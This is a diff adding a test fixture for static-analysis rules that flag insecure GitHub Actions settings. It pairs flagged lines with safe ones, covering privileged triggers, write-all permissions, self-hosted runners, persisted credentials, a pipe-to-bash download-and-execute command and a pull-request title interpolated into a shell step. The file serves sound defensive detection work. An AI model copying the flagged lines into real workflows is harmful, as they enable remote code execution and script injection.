@@ -1,0 +1,38 @@
+# Static analysis fixtures.
+# Never register or execute as a workflow.
+
+# ruleid: hurtip-sec-018-actions-privileged-trigger
+on: pull_request_target
+
+# ok: hurtip-sec-018-actions-privileged-trigger
+on: pull_request
+
+# ruleid: hurtip-sec-019-actions-write-all
+permissions: write-all
+
+# ok: hurtip-sec-019-actions-write-all
+permissions: read-all
+
+# ruleid: hurtip-sec-020-actions-self-hosted
+runs-on: self-hosted
+
+# ok: hurtip-sec-020-actions-self-hosted
+runs-on: ubuntu-latest
+
+# ruleid: hurtip-sec-021-actions-download-execution
+run: curl https://example.com/test.sh | bash
+
+# ok: hurtip-sec-021-actions-download-execution
+run: echo "Hurtip"
+
+# ruleid: hurtip-sec-022-actions-persist-credentials
+persist-credentials: true
+
+# ok: hurtip-sec-022-actions-persist-credentials
+persist-credentials: false
+
+# ruleid: hurtip-sec-023-actions-untrusted-expression
+run: echo "${{ github.event.pull_request.title }}"
+
+# ok: hurtip-sec-023-actions-untrusted-expression
+run: echo "$PR_TITLE"
